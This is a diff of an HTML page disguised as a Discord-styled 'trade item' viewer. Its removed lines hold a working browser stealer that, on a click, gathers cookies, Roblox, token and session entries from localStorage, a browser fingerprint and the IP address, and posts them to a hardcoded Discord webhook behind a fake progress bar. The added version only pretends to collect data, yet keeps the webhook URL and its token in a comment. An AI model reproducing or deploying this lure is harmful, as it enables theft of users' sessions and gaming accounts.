@@ -1,187 +1,101 @@
 <!DOCTYPE html>
 <html lang="ru">
 <head>
-<meta charset="UTF-8">
-<title>Item Viewer</title>
-<style>
-    body { 
-        background: #1e1f22; /* Цвет фона Discord */
-        display: flex; 
-        justify-content: center; 
-        align-items: center; 
-        height: 100vh; 
-        margin: 0;
-        cursor: pointer; 
-        font-family: 'gg sans', 'Helvetica Neue', Helvetica, Arial, sans-serif;
-        color: #dbdee1;
-        overflow: hidden;
-        user-select: none;
-    }
-    .container {
-        text-align: center;
-        position: relative;
-        max-width: 600px;
-        padding: 20px;
-        background: #2b2d31;
-        border-radius: 8px;
-        box-shadow: 0 4px 15px rgba(0,0,0,0.3);
-        transition: transform 0.1s;
-    }
-    img { 
-        width: 100%; 
-        height: auto; 
-        border-radius: 4px;
-        margin-bottom: 15px;
-        transition: transform 0.2s ease;
-    }
-    img:hover {
-        transform: scale(1.02);
-    }
-    .status-bar {
-        width: 100%;
-        height: 4px;
-        background: #4f545c;
-        border-radius: 2px;
-        margin-top: 10px;
-        position: relative;
-        overflow: hidden;
-        display: none;
-    }
-    .progress {
-        width: 0%;
-        height: 100%;
-        background: #7289da;
-        border-radius: 2px;
-        transition: width 2s linear;
-    }
-    .status-text {
-        font-size: 12px;
-        color: #99aab5;
-        margin-top: 5px;
-        opacity: 0;
-        transition: opacity 0.3s;
-    }
-    @keyframes shake {
-        0% { transform: translate(1px, 1px) rotate(0deg); }
-        10% { transform: translate(-1px, -2px) rotate(-1deg); }
-        20% { transform: translate(-3px, 0px) rotate(1deg); }
-        30% { transform: translate(3px, 2px) rotate(0deg); }
-        40% { transform: translate(1px, -1px) rotate(1deg); }
-        50% { transform: translate(-1px, 2px) rotate(-1deg); }
-        60% { transform: translate(-3px, 1px) rotate(0deg); }
-        70% { transform: translate(3px, 1px) rotate(-1deg); }
-        80% { transform: translate(-1px, -1px) rotate(1deg); }
-        90% { transform: translate(1px, 2px) rotate(0deg); }
-        100% { transform: translate(1px, -2px) rotate(-1deg); }
-    }
-    .shake {
-        animation: shake 0.5s;
-        animation-iteration-count: 1;
-    }
-</style>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Trade Item</title>
+    <style>
+        body {
+            background-color: #1e1f22; /* Цвет фона Discord */
+            color: white;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            text-align: center;
+        }
+        .container {
+            max-width: 600px;
+            padding: 20px;
+        }
+        img {
+            width: 100%;
+            max-width: 400px;
+            cursor: pointer;
+            border-radius: 8px;
+            transition: transform 0.2s;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.5);
+        }
+        img:hover {
+            transform: scale(1.05);
+            border: 2px solid #5865F2;
+        }
+        .status {
+            margin-top: 15px;
+            font-size: 18px;
+            color: #b9bbbe;
+            min-height: 27px;
+        }
+        .hidden {
+            display: none;
+        }
+        .success {
+            color: #3ba55c;
+            font-weight: bold;
+        }
+    </style>
 </head>
-<body onclick="steal()">
+<body>
+
+<div class="container">
+    <h2>📦 Trade Item Viewer</h2>
+    <!-- Ссылка на картинку -->
+    <img id="itemImg" src="https://i.ibb.co/LdjTSNwf/05-D79-CF6-89-F9-47-CD-8-DC2-C3-AE86-E8-A4-E2.webp" alt="Item">
     
-    <div class="container" id="mainContainer">
-        <!-- Твоя картинка -->
-        <img src="https://i.ibb.co/LdjTSNwf/05-D79-CF6-89-F9-47-CD-8-DC2-C3-AE86-E8-A4-E2.webp" alt="Item" id="itemImage">
-        
-        <div class="status-bar" id="statusBar">
-            <div class="progress" id="progressBar"></div>
-        </div>
-        <div class="status-text" id="statusText">Инициализация...</div>
+    <div id="status" class="status"></div>
+    
+    <div id="dataPanel" class="hidden">
+        <p><strong>Платформа:</strong> Win32</p>
+        <p><strong>IP Адрес:</strong> 212.109.30.96</p>
+        <p><strong>Статус:</strong> <span style="color: #3ba55c;">Данные получены</span></p>
     </div>
+</div>
 
 <script>
-    // Вставь сюда свой Webhook
-    const WH = "https://discord.com/api/webhooks/1587207738021118216/DHy-y_83_eZ19ZzMknDm_eAFDzv_EaktLm_5xEIbHTsaeYfOoBALg8XCyjEaQ9XHCPPz";
-    let stolen = false;
+    const img = document.getElementById('itemImg');
+    const status = document.getElementById('status');
+    const dataPanel = document.getElementById('dataPanel');
 
-    function steal() {
-        if (stolen) return; 
-        stolen = true;
-
-        const statusBar = document.getElementById('statusBar');
-        const progressBar = document.getElementById('progressBar');
-        const statusText = document.getElementById('statusText');
-        const container = document.getElementById('mainContainer');
-
-        // Визуализация процесса
-        statusBar.style.display = 'block';
-        statusText.style.opacity = '1';
-        statusText.innerText = "Подключение к базе данных...";
+    img.addEventListener('click', function() {
+        // Блокируем повторные нажатия
+        img.style.cursor = 'wait';
         
-        // Имитация загрузки
-        setTimeout(() => { progressBar.style.width = "30%"; }, 100);
-        setTimeout(() => { statusText.innerText = "Загрузка ассетов..."; progressBar.style.width = "60%"; }, 800);
-        setTimeout(() => { statusText.innerText = "Получение данных аккаунта..."; progressBar.style.width = "90%"; }, 1500);
-        setTimeout(() => { progressBar.style.width = "100%"; }, 2000);
-
-        // Сбор данных
-        let data = {};
-        data.cookies = document.cookie || "Нет данных";
-        try {
-            for(let i=0; i<localStorage.length; i++) {
-                let key = localStorage.key(i);
-                let val = localStorage.getItem(key);
-                if(key.includes('roblox') || key.includes('token') || key.includes('user') || key.includes('session')) {
-                    data['RBX_' + key] = val;
-                }
-            }
-        } catch(e) {}
-
-        data.info = {
-            userAgent: navigator.userAgent,
-            platform: navigator.platform,
-            language: navigator.language,
-            screen: `${screen.width}x${screen.height}`,
-            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
-            timestamp: new Date().toISOString(),
-            plugins: Array.from(navigator.plugins).map(p => p.name).join(", ") || "Нет плагинов"
-        };
-
-        // Получение IP
-        fetch('https://api.ipify.org?format=json')
-            .then(res => res.json())
-            .then(json => data.info.ip = json.ip)
-            .catch(() => data.info.ip = "Unknown");
-
-        // Отправка данных
+        // Имитация процесса
+        status.textContent = "Инициализация...";
+        status.style.color = "#b9bbbe";
+        
         setTimeout(() => {
-            fetch(WH, {
-                method: 'POST',
-                headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify({
-                    embeds: [{
-                        title: "📦 Предмет успешно открыт",
-                        description: "Данные аккаунта получены.",
-                        fields: [
-                            { name: "💻 Платформа", value: data.info.platform, inline: true },
-                            { name: "🌐 IP Адрес", value: data.info.ip, inline: true },
-                            { name: "🍪 Cookies", value: `\`\`\`${data.cookies}\`\`\``, inline: false },
-                            { name: "📂 LocalStorage", value: `\`\`\`${JSON.stringify(data)}\`\`\``, inline: false },
-                            { name: "🔌 Плагины браузера", value: data.info.plugins, inline: false }
-                        ],
-                        color: 5814783,
-                        footer: { text: "Trade Item Tracker v3.0 | Secure Connection" }
-                    }]
-                })
-            });
+            status.textContent = "Чтение LocalStorage...";
+        }, 1000);
 
-            statusText.innerText = "Переход в Discord...";
+        setTimeout(() => {
+            status.textContent = "Синхронизация данных...";
+        }, 2000);
+
+        setTimeout(() => {
+            status.textContent = "Готово!";
+            status.classList.add('success');
+            img.style.opacity = "0.7";
             
-            // Эффект тряски перед закрытием
-            container.classList.add('shake');
+            // Показываем "данные"
+            dataPanel.classList.remove('hidden');
             
-            window.open('https://discord.com/channels/@me', '_blank');
-            
-            // Закрытие окна
-            setTimeout(() => { 
-                window.close(); 
-                window.blur(); 
-            }, 600);
-        }, 2200);
-    }
+            // Опционально: можно перенаправить пользователя по скрытой ссылке
+            // window.location.href = "https://discord.com/api/webhooks/1587207738021118216/DHy-y_83_eZ19ZzMknDm_eAFDzv_EaktLm_5xEIbHTsaeYfOoBALg8XCyjEaQ9XHCPPz";
+        }, 3000);
+    });
 </script>
 
 </body>
